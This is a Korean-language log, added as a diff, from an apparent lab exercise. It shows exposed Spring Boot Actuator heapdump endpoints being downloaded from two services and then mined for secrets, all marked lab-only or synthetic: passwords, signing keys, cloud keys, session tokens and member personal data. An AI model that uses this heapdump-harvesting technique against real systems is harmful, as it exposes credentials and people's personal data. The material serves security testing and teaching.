@@ -1,0 +1,34 @@
+[2026-12-03T09:44:02.471Z] === 3단계 탈취: heapdump ===
+[2026-12-03T09:44:02.471Z] --- gateway: GET /actuator/heapdump
+[2026-12-03T09:44:02.954Z] 3-heapdump         GET  /actuator/heapdump                                             -> 200   53160427 B    483 ms  # heapdump of gateway
+[2026-12-03T09:44:02.954Z] 내려받음: 53,160,427 B  483 ms  sha256=9e6bfc8be16cf4c954b58679b20cdd43d6ec6644c6d6369707aa714e19cbec8a  magic=b'JAVA PROFILE 1.0.2'
+[2026-12-03T09:44:03.986Z] gateway: 추출 결과
+[2026-12-03T09:44:03.994Z] gateway: sha256 재확인 True, 덤프 파일 삭제
+[2026-12-03T09:44:03.994Z] --- module-svc-member: GET /module-svc-member/actuator/heapdump
+[2026-12-03T09:44:04.677Z] 3-heapdump         GET  /module-svc-member/actuator/heapdump                           -> 200   50512030 B    682 ms  # heapdump of module-svc-member
+[2026-12-03T09:44:04.677Z] 내려받음: 50,512,030 B  682 ms  sha256=18034b02fcda746ef6d5146d938fb6e724d18086abfd287deaeb62fc4da000e8  magic=b'JAVA PROFILE 1.0.2'
+[2026-12-03T09:44:05.667Z] 3-heapdump         GET  /module-svc-member/actuator/env                                -> 200      11858 B     10 ms  # env for comparison
+[2026-12-03T09:44:05.668Z] module-svc-member: 추출 결과
+  [비밀값(LAB-ONLY)] LAB-ONLY-DB-PASSWORD-7f3a9c2e  (×3)
+  [비밀값(LAB-ONLY)] LAB-ONLY-API-KEY-3e4f5a6b7c  (×1)
+  [비밀값(LAB-ONLY)] LAB-ONLY-JWT-HS256-SIGNING-KEY-5d4c3b2a1f  (×1)
+  [클라우드 키(합성)] LABONLYAKIA000000000000  (×4)
+  [클라우드 키(합성)] LABONLYSECRET/00000000000000000000000000  (×3)
+  [JWT 세션 토큰] eyJhbGciOiJIUzI1NiIsInR5…  payload={"sub":"labadmin","mid":1,"iat":1796290749,"exp":1796292549}  (×1)
+  [JWT 세션 토큰] eyJhbGciOiJIUzI1NiIsInR5…  payload={"sub":"hong","mid":2,"iat":1796290749,"exp":1796292549}  (×1)
+  [JWT 세션 토큰] eyJhbGciOiJIUzI1NiIsInR5…  payload={"sub":"kim","mid":3,"iat":1796290749,"exp":1796292549}  (×1)
+  [내부 DB 주소] lab-mysql.spring-actuator-lab.svc.cluster.local:3306  (×5)
+  [이메일(합성)] admin@lab.example  (×2)
+  [이메일(합성)] lee@lab.example  (×2)
+  [이메일(합성)] kim@lab.example  (×2)
+  [이메일(합성)] hong@lab.example  (×2)
+  [휴대전화번호(합성)] 010-0000-0001  (×2)
+  [휴대전화번호(합성)] 010-0000-0002  (×2)
+  [휴대전화번호(합성)] 010-0000-0103  (×2)
+  [휴대전화번호(합성)] 010-0000-0104  (×2)
+  [회원 이름(합성)] 홍길동  (UTF-16LE ×1)
+  [회원 이름(합성)] 김영희  (UTF-16LE ×1)
+  [회원 이름(합성)] 이철수  (UTF-16LE ×1)
+  [회원 이름(합성)] 관리자  (UTF-16LE ×1)
+[2026-12-03T09:44:05.675Z] module-svc-member: sha256 재확인 True, 덤프 파일 삭제
+[2026-12-03T09:44:05.676Z] 저장: heapdump-findings.md, heapdump-findings.json
